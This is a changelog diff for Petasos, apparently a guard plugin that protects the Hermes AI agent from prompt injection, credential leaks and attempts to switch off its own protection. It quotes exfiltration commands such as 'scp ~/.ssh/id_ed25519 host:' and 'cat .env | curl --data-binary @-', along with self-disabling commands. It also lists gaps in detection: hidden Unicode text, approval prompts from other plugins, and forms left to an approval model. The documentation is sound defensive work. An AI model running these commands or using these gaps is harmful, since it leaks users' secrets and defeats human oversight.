@@ -125,6 +125,13 @@ All notable changes to Petasos are documented here. Format follows [Keep a Chang
   It lists what Petasos misses, how much ordinary text is noticed
   [at each job and strictness](bench/false-alarms.md), and what an `Enforcer`
   decides about the tool calls a published set of attacks asks for.
+  The built-in check noticed 63.0% of the 6,121 attacks. A noticed tool result
+  reaches the agent with a notice above it. It is not held back, and the page
+  does not count it as caught. The check caught 1,080 attacks, and 1,054 of
+  those hold a well-known line that tells the agent to ignore its
+  instructions. Of the 992 InjecAgent tool results without that line, it
+  noticed 43.5% and caught none. Of the 1,469 ordinary texts it noticed 8 and
+  caught none.
 
 - The [hardening guide](docs/deployment/hardening.md) gives the steps to take
   before leaving an agent unattended, and the
@@ -257,6 +264,17 @@ Found by an outside review of the redesign before release.
   this. A Petasos rule that you allowed permanently in Hermes stays allowed in
   every turn, except for changes to the agent's protection and commands it
   cannot read.
+- When another plugin checks tool calls before Petasos does, Hermes could show
+  a person that plugin's question in place of Petasos's, and a yes would let
+  the call through. Petasos now refuses three kinds of call in that case and
+  asks nobody: a change to the agent's protection, a command that sends a key
+  or credential file, and a command it cannot read. An earlier "for this
+  session" answer still covers changes of its kind. The refusal names the
+  plugin when its name is plain, and says how you can do it yourself, outside
+  the agent. It holds even when the other plugin never asks, because Petasos
+  cannot tell. A default install of Hermes has no such plugin switched on. Of
+  the plugins that come with Hermes, this applies to `disk-cleanup` once you
+  switch it on. `security-guidance` loads after Petasos and changes nothing.
 - The guard reads commands that are put together while they run: held in
   variables, aliases, functions or encoded text, written to a script or a list
   of arguments by the same command, or handed to another shell or to `node`,
@@ -286,24 +304,40 @@ Found by an outside review of the redesign before release.
   credential file to another machine, as in `scp ~/.ssh/id_ed25519 host:` or
   `scp .env host:`. It knows a file by its name, its folder or where a link
   leads, and opens none. A `cert.pem` that holds a private key goes through,
-  and so does a key under a name of your own. The programs it knows are `curl`,
-  `wget`, `scp`, `rsync`, `nc`, cloud storage tools and others. It follows the
-  file through pipes, variables and a copy made in the same command. The
-  question names up to eight files for each program. An answer to it covers
-  that one call, also when it is given for the session, and the question adds
-  no risk. A job that blocks risky commands, such as research, blocks the
-  command, and so does any job when nobody can be asked. When Hermes itself
-  puts the command to a person or to its approval model, Petasos leaves it to
-  Hermes. For Hermes's own `.env` Petasos asks a person itself when only the
-  approval model would judge the command, but only in some forms: `curl -T`,
-  `wget --post-file`, and a file handed over with `<`, which Petasos asks about
-  whoever judges it. Other forms, such as `curl -d @.env` or `cat .env | curl
-  --data-binary @-`, are left to the approval model. Petasos does not see a
-  file that an earlier call copied to another name, what is in a script file,
-  or a program that opens its own connection, as Python's `requests` does. The
-  [scanner reference](docs/reference/scanners.md) lists the programs and the
-  names. The rule is `petasos.syntactic.command.credential-upload`, and
-  `rules.suppress` turns it off.
+  and so does a key under a name of your own. The programs it knows are
+  `curl`, `wget`, `scp`, `rsync`, `nc`, cloud storage tools and others. It
+  follows the file through pipes, variables and a copy made in the same
+  command. The question names up to eight files for each program. An answer to
+  it covers that one call, also when it is given for the session, and the
+  question adds no risk. A job that blocks risky commands, such as research,
+  blocks the command, and so does any job when nobody can be asked. When
+  Hermes itself puts the command to a person or to its approval model, Petasos
+  leaves it to Hermes, also once the conversation looks risky. The approval
+  model can then let a key file go without asking anyone. Hermes's own `.env`
+  is covered in part. Petasos asks a person about it itself when the command
+  is `curl -T` or `wget --post-file`, or hands the file over with `<`. In most
+  other forms it leaves Hermes's own `.env` to the approval model as well. On
+  Hermes 1.0.7 that model alone judged `curl -d @.env`, `curl -F f=@.env`,
+  `cat .env | curl --data-binary @-` and `curl -d "$(cat .env)"`. That version
+  does not flag a plain `scp`, `rsync` or `nc`, so Petasos asks about those.
+  With Hermes's `approvals.mode` set to `manual`, a person is asked about all
+  of them. Petasos does not see a file that an earlier call copied to another
+  name, what is in a script file, or a program that opens its own connection,
+  as Python's `requests` does. The [scanner
+  reference](docs/reference/scanners.md) lists the programs and the names. The
+  rule is `petasos.syntactic.command.credential-upload`, and `rules.suppress`
+  turns it off.
+- The guard reads what one call of `process_manage` types into a running
+  process as it reads a terminal command, so `hermes plugins disable petasos`
+  typed into a background shell asks. It cannot know the folder there, so `rm
+  -rf plugins` asks wherever it is typed. A typed line that starts with a
+  variable asks as well, and that can be a password such as `$ecret1`. Python
+  given to `browser_exec` is read too. The guard in 0.5.0 noticed neither.
+  Still missed: a command typed in pieces over several calls, and the own
+  commands of a program started in that shell, such as a database client.
+- The guard reads Petasos's and Hermes's own commands the same way when `--` or
+  an option such as `--profile` stands between their words, as in `petasos
+  config -- set enabled false`. Newer versions of Python accept that form.
 - The guard judges what `find -execdir` runs from the folders where that could
   reach a protected file, and follows a `cd` that goes through `CDPATH`. In a
   cmd script it writes out `for` loops and cut or replaced values that it can
@@ -356,8 +390,15 @@ Found by an outside review of the redesign before release.
   terminal command counts as a tool that acts, also one that only reads, such
   as `cat notes.txt`. A tool that only reads, such as `read_file`, goes ahead
   and is recorded, unless the conversation has been stopped. For a command it
-  flags, Petasos can also ask Hermes who would judge it. That step is not part
-  of the fifteen seconds, and takes longer the longer the command is.
+  flags, Petasos can also ask Hermes who would judge it. That is part of the
+  fifteen seconds, and a call whose answer comes later is refused. Petasos
+  does not put a flagged command of more than 10,000 characters to Hermes,
+  because that could take many seconds. It asks a person itself, and Hermes
+  may then ask again. This is the exception to not being asked twice.
+- Log lines, warnings and messages no longer hold a long dash. A log line with
+  a `PETASOS_` marker has a hyphen between spaces where it had the dash, and
+  its fields are unchanged. A log search that includes the dash needs the
+  hyphen now.
 - A newline inside a nested tool argument is read as a line break, so a command
   on its own line there is matched.
 - A tool argument that is a list or an object is checked as plain text is, keys
@@ -463,6 +504,16 @@ Found by an outside review of the redesign before release.
   default, have passed since the last read. Reading eight or more different
   files that quote attacks within a few minutes can stop the conversation's
   tool calls.
+- The built-in check reads text that is hidden in characters nobody can see:
+  Unicode tag characters and variation selectors. 0.5.0 noticed the characters
+  and did not read what they spell. Every rule now runs on it, and an
+  instruction found there is always high, also where the same words in plain
+  sight get only a notice. The characters in an emoji, or in the flags of
+  England, Scotland and Wales, spell nothing to check. Not covered: bits
+  written as two different zero-width characters, invisible text inside
+  Base64, and hidden words that match no rule. Turning off
+  `normalization.decode_payloads` turns this off, together with the reading of
+  Base64, hexadecimal and ROT13.
 - The built-in check finds access tokens, private keys and database passwords
   in text. The agent gets a notice when it reads one, and a call to a tool
   that sends data out is stopped when it carries one. In any other call, such
@@ -678,11 +729,28 @@ Found by an outside review of the redesign before release.
 - Try it waits while the scanners load, says that they are starting, and shows a
   verdict only when the input has been checked. When the first live call after a
   restart can get a different answer, because a check is still loading, it says
-  so.
+  so. It uses the time limits of a live call, and says that a result is
+  incomplete when a check did not finish.
 
-- Try it says when a rule recognised the input but is turned off, and whether
-  the job or your own settings turned it off. It also says when no check read
-  the input. It opens on an example that every job catches.
+- Try it says when a match is ignored, because its rule is turned off or
+  because it is less certain than the settings ask for, and whether the job or
+  your own settings chose that. It also says when no check read the input.
+
+- Try it opens on an empty box for your own text, up to 200,000 characters. You
+  pick whether the agent reads it, writes it or runs it as a shell command, or
+  you name a tool and its arguments. The match is marked in the text. When the
+  answer is Allowed, Try it also says if the same text would be caught in one of
+  the other uses. It cannot see which plugins the agent has loaded, so for a
+  change to the agent's protection it says that the agent is refused when
+  another plugin's check comes first. It also says that Petasos asks about a
+  very long command itself.
+
+- The description of Balanced says that risky text the agent reads is flagged,
+  and that a risky tool call is stopped or put to a person. The description of
+  "Check tool calls" says what is not checked when it is off: what a call
+  passes in, keys and passwords in a call that sends data out, rising risk and
+  the number of helper agents. A stopped conversation still cannot call tools,
+  and a change to the agent's protection is still refused or needs a person.
 
 - When Hermes serves none of the tab's data, the tab asks Hermes whether Petasos
   is on, names the causes that are left, and shows the command that explains a
@@ -719,7 +787,7 @@ Found by an outside review of the redesign before release.
 
 - Reference pages generated from the settings schema, layer tables, scanner registry and command parsers; rewritten Hermes and library guides with executable examples and relative-link checks.
 
-- Try it shows the pipeline's text with selected personal information hidden, a redacted preview, and this input's conversation risk with the tried thresholds; each trial stays private and disposable. The Petasos tab shows its version beside Checked and Refresh.
+- Try it shows what a text looks like with the personal information your settings select taken out. In Hermes the agent still gets the text as it is. It also shows this input's conversation risk with the tried thresholds. Each trial stays private and disposable. The Petasos tab shows its version beside Checked and Refresh.
 
 ### Changed
 
@@ -929,7 +997,8 @@ Found by an outside review of the redesign before release.
   a `session_secret` or `hash_key` for which Hermes has no value. For a secret
   it says where to save it, and never shows it. It does not compare the two
   values: when Hermes holds another one, copy the old one before you delete
-  the old section. `--proceed` stores everything else, unless the new settings
+  the old section. `petasos doctor` warns, too, while the old section holds
+  one of these and Hermes has no value for it. `--proceed` stores everything else, unless the new settings
   refuse a value. The command keeps what you have changed since the upgrade.
   Hermes saves one setting at a time, so a save can still stop half way. The
   command then says what was stored.
